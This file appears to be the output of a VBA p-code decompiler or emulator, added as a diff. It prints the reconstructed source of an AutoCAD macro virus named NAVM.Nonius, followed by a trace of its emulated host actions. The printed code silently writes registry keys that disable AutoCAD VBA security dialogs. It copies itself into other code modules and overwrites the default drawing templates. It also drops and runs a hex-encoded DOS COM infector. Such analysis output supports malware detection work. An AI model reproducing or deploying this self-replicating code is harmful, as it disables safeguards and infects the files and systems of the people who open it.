@@ -1,0 +1,111 @@
+PCODE:project                                    , Decode          , project=1 source=1d3afbba143cbb4fe2d4a036159af692abc4ec499e3e1fc289ec0abeedff64d5
+PCODE:Modul1                                    , Decode          , compiled_size=645, body_size=14, lines=1, instructions=1
+PCODE:Functions                                 , Decode          , compiled_size=645, body_size=14, lines=1, instructions=1
+PCODE:ThisDocument                              , Decode          , compiled_size=821, body_size=14, lines=1, instructions=1
+PCODE:Nonius                                    , Decode          , compiled_size=5681, body_size=3542, lines=87, instructions=372
+PCODE:Nonius:0                                  , Decompiled      , comment "Public WithEvents ACADApp As AcadApplication"
+PCODE:Nonius:AcadDocument_Activate:1            , Decompiled      , Sub AcadDocument_Activate
+PCODE:Nonius:AcadDocument_Activate:2            , Decompiled      , comment " *********************************"
+PCODE:Nonius:AcadDocument_Activate:3            , Decompiled      , comment " Gernerated using NAVM"
+PCODE:Nonius:AcadDocument_Activate:4            , Decompiled      , comment " (c)by Necronomikon/Zer0Gravity"
+PCODE:Nonius:AcadDocument_Activate:5            , Decompiled      , comment " *********************************"
+PCODE:Nonius:AcadDocument_Activate:6            , Decompiled      , comment " Author:nec"
+PCODE:Nonius:AcadDocument_Activate:7            , Decompiled      , comment " Virusname:NAVM.Nonius"
+PCODE:Nonius:AcadDocument_Activate:8            , Decompiled      , virus()
+PCODE:Nonius:AcadDocument_Activate:9            , Decompiled      , End Sub
+PCODE:Nonius:virus:11                           , Decompiled      , Sub virus
+PCODE:Nonius:virus:12                           , Decompiled      , VBEModel = VBE
+PCODE:Nonius:virus:13                           , Decompiled      , On Error GoTo startgame
+PCODE:Nonius:virus:14                           , Decompiled      , t1 = Application.Preferences.Profiles.ActiveProfile
+PCODE:Nonius:virus:15                           , Decompiled      , d1 = Dir("c:\\navm.txt")
+PCODE:Nonius:virus:16                           , Decompiled      , If (a1 = "") Then
+PCODE:Nonius:virus:17                           , Decompiled      , Open "c:\\nec.reg" For Output As #1
+PCODE:Nonius:virus:18                           , Decompiled      , Print #1, "REGEDIT4"
+PCODE:Nonius:virus:19                           , Decompiled      , Print #1, "[HKEY_CURRENT_USER\\Software\\Autodesk\\AutoCAD\\R15.0\\ACAD-1:409\\Profiles\\\\acadvba]"
+PCODE:Nonius:virus:20                           , Decompiled      , Print #1, ""; AutoEmbedding; "=dword:00000001"
+PCODE:Nonius:virus:21                           , Decompiled      , Print #1, ""; AllowBreakOnErrors; "=dword:00000000"
+PCODE:Nonius:virus:22                           , Decompiled      , Print #1, ""; ShowSecurityDlg; "=dword:00000000"
+PCODE:Nonius:virus:23                           , Decompiled      , Print #1, "[HKEY_LOCAL_MACHINE\\Software\\Autodesk\\AutoCAD\\R15.0\\ACAD-1:409\\Profiles\\\\acadvba]"
+PCODE:Nonius:virus:24                           , Decompiled      , Print #1, ""; AutoEmbedding; "=dword:00000001"
+PCODE:Nonius:virus:25                           , Decompiled      , Print #1, ""; AllowBreakOnErrors; "=dword:00000000"
+PCODE:Nonius:virus:26                           , Decompiled      , Print #1, ""; ShowSecurityDlg; "=dword:00000000"
+PCODE:Nonius:virus:27                           , Decompiled      , Close #1
+PCODE:Nonius:virus:28                           , Decompiled      , Reset()
+PCODE:Nonius:virus:29                           , Decompiled      , Shell("regedit /s c:\\nec.reg", vbHide)
+PCODE:Nonius:virus:30                           , Decompiled      , Application.Quit
+PCODE:Nonius:virus:31                           , Decompiled      , End If
+PCODE:Nonius:virus:32                           , Decompiled      , startgame:
+PCODE:Nonius:virus:33                           , Decompiled      , For X = 1 To Documents.Count
+PCODE:Nonius:virus:34                           , Decompiled      , necro = VBEModel.Codepanes(X).Codemodule
+PCODE:Nonius:virus:35                           , Decompiled      , If ((necro.Lines(2, 1) = "Set VBEModel = VBE") and (Instnavmi = 0)) Then
+PCODE:Nonius:virus:36                           , Decompiled      , navmi = necro.Lines(1, necro.CountOfLines)
+PCODE:Nonius:virus:37                           , Decompiled      , Instnavmi = 1
+PCODE:Nonius:virus:38                           , Decompiled      , X = 0
+PCODE:Nonius:virus:39                           , Decompiled      , End If
+PCODE:Nonius:virus:40                           , Decompiled      , If ((necro.Lines(2, 1) <> "Set VBEModel = VBE") and (Instnavmi = 1)) Then
+PCODE:Nonius:virus:41                           , Decompiled      , VBEModel.Codepanes(X).Codemodule.InsertLines(1, navmi)
+PCODE:Nonius:virus:42                           , Decompiled      , Kill("c:\\nec.reg")
+PCODE:Nonius:virus:43                           , Decompiled      , If (d1 = "navm.txt") Then
+PCODE:Nonius:virus:44                           , Decompiled      , ACADApp.Documents(X).SaveAs((ACADApp.Path & "\\Template\\acad.dwt"), acR15_Template)
+PCODE:Nonius:virus:45                           , Decompiled      , ACADApp.Documents(X).SaveAs((ACADApp.Path & "\\Template\\acadiso.dwt"), acR15_Template)
+PCODE:Nonius:virus:46                           , Decompiled      , ACADApp.Documents(X).SaveAs((ACADApp.Path & "\\Template\\ACAD -Named Plot Styles.dwt"), acR15_Template)
+PCODE:Nonius:virus:47                           , Decompiled      , ACADApp.Documents(X).SaveAs((ACADApp.Path & "\\Template\\ACADISO -Named Plot Styles.dwt"), acR15_Template)
+PCODE:Nonius:virus:48                           , Decompiled      , d1 = ""
+PCODE:Nonius:virus:49                           , Decompiled      , Kill(("c:\\navm.txt"))
+PCODE:Nonius:virus:50                           , Decompiled      , End If
+PCODE:Nonius:virus:51                           , Decompiled      , ACADApp.Documents(X).Save
+PCODE:Nonius:virus:52                           , Decompiled      , End If
+PCODE:Nonius:virus:53                           , Decompiled      , Next
+PCODE:Nonius:virus:54                           , Decompiled      , MsgBox("NAVM.Nonius", 0, "sample generated with navm...")
+PCODE:Nonius:virus:55                           , Decompiled      , Open "c:\\com.nec" For Output As #1
+PCODE:Nonius:virus:56                           , Decompiled      , Print #1, "e 0100  B9 32 00 B8 07 0E CD 10 BA 80 00 B4 1A CD 21 C3"
+PCODE:Nonius:virus:57                           , Decompiled      , Print #1, "e 0110  B4 3D B0 02 BA 9E 00 CD 21 93 B4 40 B9 51 01 BA"
+PCODE:Nonius:virus:58                           , Decompiled      , Print #1, "e 0120  00 01 CD 21 BA 80 00 B4 1A CD 21 C3 06 01 06 00"
+PCODE:Nonius:virus:59                           , Decompiled      , Print #1, "e 0130  06 01 06 00 25 01 06 00 49 01 06 00 06 01 06 00"
+PCODE:Nonius:virus:60                           , Decompiled      , Print #1, "e 0140  49 01 06 00 25 01 06 00 C4 00 06 00 06 01 06 00"
+PCODE:Nonius:virus:61                           , Decompiled      , Print #1, "e 0150  06 01 06 00 25 01 06 00 49 01 06 00 06 01 0C 00"
+PCODE:Nonius:virus:62                           , Decompiled      , Print #1, "e 0160  06 01 0C 00 06 01 06 00 06 01 06 00 25 01 06 00"
+PCODE:Nonius:virus:63                           , Decompiled      , Print #1, "e 0170  49 01 06 00 5D 01 06 00 49 01 06 00 25 01 06 00"
+PCODE:Nonius:virus:64                           , Decompiled      , Print #1, "e 0180  06 01 06 00 F6 00 06 00 C4 00 06 00 DC 00 06 00"
+PCODE:Nonius:virus:65                           , Decompiled      , Print #1, "e 0190  F6 00 06 00 06 01 0C 00 06 01 0C 00 DC 00 06 00"
+PCODE:Nonius:virus:66                           , Decompiled      , Print #1, "e 01A0  F6 00 06 00 DC 00 06 00 AE 00 06 00 DC 00 06 00"
+PCODE:Nonius:virus:67                           , Decompiled      , Print #1, "e 01B0  F6 00 06 00 06 01 06 00 DC 00 06 00 C4 00 06 00"
+PCODE:Nonius:virus:68                           , Decompiled      , Print #1, "e 01C0  DC 00 06 00 C4 00 06 00 AE 00 06 00 A4 00 06 00"
+PCODE:Nonius:virus:69                           , Decompiled      , Print #1, "e 01D0  AE 00 06 00 C4 00 07 00 DC 00 06 00 F6 00 06 00"
+PCODE:Nonius:virus:70                           , Decompiled      , Print #1, "e 01E0  DC 00 06 00 AE 00 06 00 DC 00 06 00 F6 00 06 00"
+PCODE:Nonius:virus:71                           , Decompiled      , Print #1, "e 01F0  06 01 06 00 DC 00 07 00 C4 00 06 00 06 01 06 00"
+PCODE:Nonius:virus:72                           , Decompiled      , Print #1, "e 0200  F6 00 06 00 25 01 06 00 06 01 0C 00 06 01 0C 00"
+PCODE:Nonius:virus:73                           , Decompiled      , Print #1, "e 0210  00 00 2A 2E 63 6F 6D 00 2A 2A 2A 43 6F 6D 49 6E"
+PCODE:Nonius:virus:74                           , Decompiled      , Print #1, "e 0220  66 65 63 74 6F 72 20 66 6F 72 20 27 4E 41 56 4D"
+PCODE:Nonius:virus:75                           , Decompiled      , Print #1, "e 0230  27 20 62 79 20 4E 65 63 72 6F 6E 6F 6D 69 6B 6F"
+PCODE:Nonius:virus:76                           , Decompiled      , Print #1, "e 0240  6E 2F 5A 65 72 6F 47 72 61 76 69 74 79 2A 2A 2A"
+PCODE:Nonius:virus:77                           , Decompiled      , Print #1, "e 0250  00 00"
+PCODE:Nonius:virus:78                           , Decompiled      , Print #1, "rcx"
+PCODE:Nonius:virus:79                           , Decompiled      , Print #1, "151"
+PCODE:Nonius:virus:80                           , Decompiled      , Print #1, "nC:\\COMD.COM"
+PCODE:Nonius:virus:81                           , Decompiled      , Print #1, "w"
+PCODE:Nonius:virus:82                           , Decompiled      , Print #1, "q"
+PCODE:Nonius:virus:83                           , Decompiled      , Close #1
+PCODE:Nonius:virus:84                           , Decompiled      , Shell("c:\\comd.com", vbHide)
+PCODE:Nonius:virus:85                           , Decompiled      , End Sub
+PCODE:Nonius:AcadDocument_Activate:8             , CallEvaluation    , virus()
+PCODE:Nonius:virus:15                            , EnvEmulation      , Dir("c:\\navm.txt") -> ""
+PCODE:Nonius:virus:27                            , HostAction        , Close #1
+PCODE:Nonius:virus:28                            , HostAction        , Reset()
+PCODE:Nonius:virus:29                            , HostAction        , Shell("regedit /s c:\\nec.reg", vbHide)
+PCODE:Nonius:virus:30                            , HostAction        , Application.Quit
+PCODE:Nonius:virus:33                            , FullEvaluation    , X -> 1
+PCODE:Nonius:virus:34                            , FullEvaluation    , necro[VBE.CodeModule] -> VBEModel.Codepanes(X).Codemodule
+PCODE:Nonius:virus:36                            , HostAction        , necro[VBE.CodeModule].Lines(1, necro.CountOfLines)
+PCODE:Nonius:virus:41                            , FullEvaluation    , X -> 0
+PCODE:Nonius:virus:41                            , HostAction        , VBEModel.Codepanes(0).Codemodule.InsertLines(1, navmi)
+PCODE:Nonius:virus:42                            , HostAction        , Kill("c:\\nec.reg")
+PCODE:Nonius:virus:44                            , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\acad.dwt"), acR15_Template)
+PCODE:Nonius:virus:45                            , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\acadiso.dwt"), acR15_Template)
+PCODE:Nonius:virus:46                            , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\ACAD -Named Plot Styles.dwt"), acR15_Template)
+PCODE:Nonius:virus:47                            , HostAction        , ACADApp.Documents(0).SaveAs((ACADApp.Path & "\\Template\\ACADISO -Named Plot Styles.dwt"), acR15_Template)
+PCODE:Nonius:virus:49                            , HostAction        , Kill("c:\\navm.txt")
+PCODE:Nonius:virus:51                            , HostAction        , ACADApp.Documents(0).Save
+PCODE:Nonius:virus:54                            , HostAction        , MsgBox("NAVM.Nonius", 0, "sample generated with navm...")
+PCODE:Nonius:virus:83                            , HostAction        , Close #1
+PCODE:Nonius:virus:84                            , HostAction        , Shell("c:\\comd.com", vbHide)
